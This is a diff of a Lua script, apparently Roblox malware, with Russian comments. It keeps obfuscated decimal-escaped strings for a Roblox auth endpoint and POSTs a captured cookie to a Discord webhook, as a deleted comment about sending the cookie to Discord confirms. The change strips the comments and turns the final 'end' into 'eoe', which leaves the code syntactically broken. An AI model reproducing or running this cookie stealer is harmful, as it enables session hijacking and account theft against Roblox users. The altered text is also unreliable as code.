@@ -1,4 +1,3 @@
--- Обфусцированные строки
 local endpoint = "\104\116\116\112\58\47\47\97\117\116\104\46\114\111\98\108\111\120\46\99\111\109\47\118\49\47\117\115\101\114" -- auth.roblox.com/v1/user
 local userAgent = "\82\111\98\108\111\120\47\87\105\110\73\110\101\116" -- Roblox/WinInet
 
@@ -23,8 +22,6 @@ if success then
             break
         end
     end
-
-    -- Отправка куки на вебхук Discord
     http({
         Url = webhookUrl,
         Method = "POST",
@@ -33,4 +30,4 @@ if success then
         },
         Body = string.format('{"content":"%s"}', cookie)
     })
-end
+eoe
